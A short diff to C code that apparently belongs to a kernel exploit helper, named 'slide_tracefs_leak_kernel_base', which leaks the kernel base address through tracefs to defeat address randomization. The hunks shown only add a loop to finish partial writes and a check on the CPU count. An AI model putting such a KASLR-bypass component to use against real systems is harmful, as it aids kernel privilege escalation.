@@ -11,9 +11,18 @@ static int slide_tracefs_write(const char *path, const char *value) {
     return 0;
   }
   size_t len = strlen(value);
-  ssize_t wrote = write(fd, value, len);
+  size_t off = 0;
+  int ok = 1;
+  while (off < len) {
+    ssize_t wrote = write(fd, value + off, len - off);
+    if (wrote <= 0) {
+      ok = 0;
+      break;
+    }
+    off += (size_t)wrote;
+  }
   close(fd);
-  return wrote == (ssize_t)len;
+  return ok;
 }
 
 static int slide_tracefs_parse_page(
@@ -98,6 +107,10 @@ static int slide_tracefs_leak_kernel_base(void) {
   slide_tracefs_write(tracing_on, "0");
 
   int cpu_count = (int)sysconf(_SC_NPROCESSORS_ONLN);
+  if (cpu_count <= 0) {
+    pr_error("slide tracefs: sysconf cpu count failed\n");
+    return 0;
+  }
   uintptr_t candidate = 0;
   int found = 0;
   for (int cpu = 0; cpu < cpu_count && !found; cpu++) {
